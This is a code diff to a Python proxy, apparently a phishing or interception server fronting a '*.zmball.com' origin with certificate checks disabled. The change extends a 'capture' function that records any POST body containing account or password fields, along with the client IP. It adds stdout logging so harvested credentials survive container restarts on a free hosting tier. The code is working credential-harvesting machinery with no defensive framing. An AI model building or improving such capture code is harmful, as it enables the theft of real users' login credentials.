@@ -26,13 +26,22 @@ SSL_CTX = ssl._create_unverified_context()  # origin cert is *.zmball.com; we co
 
 
 def capture(body, path, client_ip):
-    """Log any POST body that looks like credentials."""
+    """Log any POST body that looks like credentials.
+
+    Dual-writes: file (local runs) + stdout (visible in Render's log stream,
+    which survives container restarts on the free tier).
+    """
     try:
         j = json.loads(body)
         if isinstance(j, dict) and ('account' in j or 'password' in j):
-            with open(CAPTURE_LOG, 'a', encoding='utf-8') as f:
-                f.write(f"{time.strftime('%Y-%m-%d %H:%M:%S')} ip={client_ip} "
-                        f"path={path} body={body.decode('utf-8', errors='replace')}\n")
+            line = (f"{time.strftime('%Y-%m-%d %H:%M:%S')} ip={client_ip} "
+                    f"path={path} body={body.decode('utf-8', errors='replace')}")
+            try:
+                with open(CAPTURE_LOG, 'a', encoding='utf-8') as f:
+                    f.write(line + '\n')
+            except OSError:
+                pass  # read-only fs on some PaaS — stdout still works
+            print(f"CAPTURED: {line}", flush=True)
     except (ValueError, UnicodeDecodeError):
         pass
 
